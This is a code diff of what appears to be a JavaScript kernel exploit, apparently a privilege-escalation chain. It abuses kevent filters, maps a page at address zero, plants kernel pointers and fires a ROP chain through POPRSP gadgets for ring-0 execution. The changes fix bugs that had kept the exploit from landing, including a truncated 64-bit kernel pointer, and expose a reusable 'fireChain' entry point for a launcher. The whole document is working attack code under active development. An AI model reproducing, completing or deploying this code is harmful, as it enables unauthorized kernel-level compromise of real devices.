@@ -38,6 +38,10 @@ function rotKevent(arg1, targetFd, armClAddr, label) {
 }
 
 export function stage3(kva) {
+  /* The -18 filter reads/writes the fixed user page at 0, not an
+     ArrayBuffer.  Binding a high ArrayBuffer here makes every write
+     below land in unmapped memory and the kernel see garbage. */
+  if (PAGE !== 0n) b().fin("stage3 needs the MAP_FIXED page at 0 (PAGE=" + PAGE.toString(16) + ")");
   pw1(16, 239); pw1(17, 255); pw1(18, 255); pw1(19, 249);
   pw8(24, PAGE + 0x200n);
   pw8(32, PAGE + 0x300n);
@@ -51,7 +55,11 @@ export function stage3(kva) {
 
   const cl = b().allocBuf(64);
   b().zeroBuf(cl);
+  /* ident is a 64-bit uintptr_t.  Writing only the low half turned a
+     kernel pointer 0xffffffff9d... into the userland address 0x9d...,
+     which is why the plant could never land. */
   cl.dv.setUint32(0, Number(BigInt(kva) & 0xffffffffn), true);
+  cl.dv.setUint32(4, Number((BigInt(kva) >> 32n) & 0xffffffffn), true);
   cl.dv.setUint16(8, 0xffee, true);
   cl.dv.setUint16(10, 1, true);
   cl.dv.setUint32(16, 0, true);
@@ -123,6 +131,13 @@ function kb1c(idx) {
   idx = c8(idx, gad(G.PRDI)); idx = c8(idx, PAGE + 0x1700n); idx = c8(idx, gad(G.REST)); return idx;
 }
 function kgo() {
+  return fireChain(PAGE + 0x1000n);
+}
+
+/* Fire the -23 ring-0 door with POPRSP/chain at the two slots the
+ * filter reads.  Exported so the PKB launcher can reuse the same door
+ * without duplicating the kevent marshalling. */
+export function fireChain(chainAddr) {
   pw8(PAGE + 0x1680n, 0n);
   const cl = b().allocBuf(64);
   b().zeroBuf(cl);
@@ -130,10 +145,10 @@ function kgo() {
   cl.dv.setUint16(8, 0xffe9, true);
   cl.dv.setUint16(10, 1, true);
   cl.dv.setBigUint64(32, gad(G.POPRSP), true);
-  cl.dv.setBigUint64(40, PAGE + 0x1000n, true);
+  cl.dv.setBigUint64(40, BigInt(chainAddr), true);
   const rc = b().scn("kevent", rootKq, cl.addr, 2, 0, 0, 0);
   const ok = pr8(PAGE + 0x1680n) === MAGIC;
-  b().log("KGO", "rc=" + rc + " marker=" + (ok ? "OK" : "MISS"));
+  b().log("FIRE", "rc=" + rc + " marker=" + (ok ? "OK" : "MISS"));
   return ok;
 }
 export function kread8(kaddr) {
